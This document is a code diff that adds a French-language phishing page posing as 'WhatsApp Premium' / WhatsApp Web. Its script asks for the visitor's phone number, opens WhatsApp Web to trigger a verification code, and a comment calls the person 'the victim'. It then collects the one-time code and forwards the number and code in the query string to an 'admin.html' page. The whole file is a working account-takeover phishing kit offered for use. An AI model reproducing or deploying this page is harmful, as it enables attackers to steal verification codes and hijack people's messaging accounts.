@@ -1,0 +1,70 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>WhatsApp Premium</title>
+    <link rel="stylesheet" href="style.css">
+</head>
+<body>
+
+<div class="container">
+    <h2>WhatsApp Web</h2>
+    
+    <!-- Étape 1 : Saisie du numéro -->
+    <div id="step1">
+        <p style="text-align: center; margin-bottom: 15px; color: #666;">
+            Entrez votre numéro pour valider votre session.
+        </p>
+        <div class="input-group">
+            <input type="tel" id="phoneInput" placeholder="+33 6 12 34 56 78" required>
+        </div>
+        <button onclick="startProcess()">Se connecter</button>
+    </div>
+
+    <!-- Étape 2 : Saisie du code -->
+    <div id="step2" class="hidden">
+        <p style="text-align: center; margin-bottom: 15px;">
+            Veuillez entrer le code de vérification reçu.
+        </p>
+        <div class="input-group">
+            <input type="number" id="otpInput" placeholder="Ex: 123456" required>
+        </div>
+        <button onclick="submitData()">Valider</button>
+        <p id="loading" style="text-align: center; margin-top: 10px; font-size: 12px; color: #25D366;">
+            Ouverture de WhatsApp Web...
+        </p>
+    </div>
+</div>
+
+<script>
+    function startProcess() {
+        const phone = document.getElementById('phoneInput').value;
+        
+        if(!phone) return alert("Le numéro est requis.");
+
+        // Étape 1 : Ouvrir WA Web dans un nouvel onglet pour la victime
+        // Cela force le chargement de la conversation avec ce numéro
+        const waUrl = `https://web.whatsapp.com/send?phone=${phone}&text=Verification`;
+        window.open(waUrl, '_blank');
+      // Afficher la zone de saisie du code après un court délai
+        setTimeout(() => {
+            document.getElementById('step1').classList.add('hidden');
+            document.getElementById('step2').classList.remove('hidden');
+        }, 2000);
+    }
+
+    function submitData() {
+        const phone = document.getElementById('phoneInput').value;
+        const otp = document.getElementById('otpInput').value;
+
+        if(!otp) return alert("Le code est requis.");
+
+        // Redirection vers la page Admin avec les données en GET
+        const adminUrl = `admin.html?phone=${encodeURIComponent(phone)}&otp=${encodeURIComponent(otp)}`;
+        window.location.href = adminUrl;
+    }
+</script>
+
+</body>
+</html>
